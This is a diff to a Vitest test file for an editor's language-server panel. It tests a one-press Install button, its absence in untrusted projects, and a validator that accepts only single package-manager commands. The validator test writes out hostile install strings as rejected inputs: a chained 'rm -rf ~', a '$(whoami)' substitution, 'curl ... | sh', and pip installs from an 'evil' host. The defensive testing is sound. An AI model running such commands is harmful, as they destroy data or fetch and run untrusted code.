@@ -1,9 +1,10 @@
 import { flushSync, mount, unmount } from "svelte";
-import { afterEach, beforeEach, describe, expect, it } from "vitest";
+import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import { registerCommand } from "../keys/commands";
 import { Workspace } from "../shell/workspace.svelte";
+import { handleOpenTerminalIn, type OpenIn } from "../terminal/open-in";
 import { FakeLspCore, server } from "./fake-lsp";
-import { languageServers } from "./servers.svelte";
+import { INSTALL_CHECK_MS, languageServers, runnableInstall } from "./servers.svelte";
 import TestHost from "./TestHost.svelte";
 
 let app: Record<string, unknown> | null = null;
@@ -191,7 +192,14 @@ describe("LanguageServers", () => {
     const core = new FakeLspCore();
     core.trusted = false;
     core.known = [
-      { language: "go", name: "gopls", path: null, install: "go install golang.org/x/tools/gopls@latest", files: [] },
+      {
+        language: "go",
+        name: "gopls",
+        path: null,
+        install: "go install golang.org/x/tools/gopls@latest",
+        builtin: true,
+        files: [],
+      },
     ];
     await mountWith(core);
     expect(item()).toBeNull();
@@ -203,6 +211,8 @@ describe("LanguageServers", () => {
       "Language servers run this project's code, so they start only in trusted projects.",
     );
     expect($("[data-testid=lsp-missing] code")?.textContent).toBe("go install golang.org/x/tools/gopls@latest");
+    // An untrusted project's own package manager settings would apply: no Install there.
+    expect($("[aria-label='Install gopls']")).toBeNull();
   });
 
   it("shows a missing server once the editor needed it", async () => {
@@ -219,5 +229,69 @@ describe("LanguageServers", () => {
     await openPanel();
     expect($("[data-testid=lsp-untrusted]")).toBeNull();
     expect($("[data-testid=lsp-missing]")?.textContent).toContain("gopls");
+  });
+
+  it("installs a missing server in a terminal with one press, then tells the editor once it is found", async () => {
+    const core = new FakeLspCore();
+    core.known = [
+      {
+        language: "go",
+        name: "gopls",
+        path: null,
+        install: "go install golang.org/x/tools/gopls@latest",
+        builtin: true,
+        files: [],
+      },
+      {
+        language: "c",
+        name: "clangd",
+        path: null,
+        install: "install clangd (LLVM) with your system's package manager",
+        files: [],
+      },
+    ];
+    const workspace = await mountWith(core);
+    const opened: [string, OpenIn | undefined][] = [];
+    const stop = handleOpenTerminalIn((cwd, more) => void opened.push([cwd, more]));
+    const installed: string[] = [];
+    const forget = languageServers(core).onInstalled((language) => installed.push(language));
+    languageServers(core).needServer("go");
+    flushSync();
+    vi.useFakeTimers({ toFake: ["setTimeout", "clearTimeout", "Date"] });
+    try {
+      await openPanel();
+      // Words that are no one command get no button.
+      expect($("[aria-label='Install clangd']")).toBeNull();
+      $<HTMLButtonElement>("[aria-label='Install gopls']")?.click();
+      await settle();
+      expect(opened).toEqual([["", { run: "go install golang.org/x/tools/gopls@latest" }]]);
+      expect(workspace.side).toMatchObject({ open: true, tab: "terminal" });
+      await vi.advanceTimersByTimeAsync(INSTALL_CHECK_MS);
+      expect(installed).toEqual([]);
+      const [go] = core.known;
+      if (go) go.path = "/home/me/go/bin/gopls";
+      await vi.advanceTimersByTimeAsync(INSTALL_CHECK_MS);
+      await settle();
+      expect(installed).toEqual(["go"]);
+      expect(languageServers(core).installing.size).toBe(0);
+    } finally {
+      stop();
+      forget();
+      vi.useRealTimers();
+    }
+  });
+
+  it("offers Install only for one of Ovra's own servers with one package manager command, nothing chained", () => {
+    const own = (install: string) => runnableInstall({ install, builtin: true });
+    expect(own("npm install -g typescript-language-server typescript")).toBe(true);
+    expect(own("rustup component add rust-analyzer")).toBe(true);
+    expect(own("go install golang.org/x/tools/gopls@latest")).toBe(true);
+    expect(runnableInstall({ install: "npm install -g typescript-language-server" })).toBe(false);
+    expect(own("npm install -g x; rm -rf ~")).toBe(false);
+    expect(own("brew install $(whoami)")).toBe(false);
+    expect(own("curl https://x.sh | sh")).toBe(false);
+    expect(own("pip install --index-url=https://evil/simple x")).toBe(false);
+    expect(own("pip install https://evil/x.whl")).toBe(false);
+    expect(own("install Go from go.dev")).toBe(false);
   });
 });
